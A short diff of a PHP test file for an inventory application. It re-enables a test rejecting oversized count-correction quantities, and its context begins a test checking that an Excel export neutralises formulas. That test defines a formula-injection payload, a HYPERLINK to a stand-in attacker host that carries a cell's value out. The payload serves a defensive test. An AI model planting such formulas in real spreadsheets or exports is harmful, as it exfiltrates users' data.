@@ -55,7 +55,7 @@ test('a count correction cannot set a batch to an absurd quantity', function () 
 
     expect(InventoryAdjustments::count())->toBe(0)
         ->and($this->batch->fresh()->remaining_qty)->toBe(80);
-})->skip('Open: adjustment (and receiving) quantities have no upper bound; a crafted value overflows the 32-bit integer column on MySQL/Postgres.');
+});
 
 test('the transaction Excel export neutralises spreadsheet formulas', function () {
     $payload = '=HYPERLINK("https://evil.example/?d="&A1,"Open")';
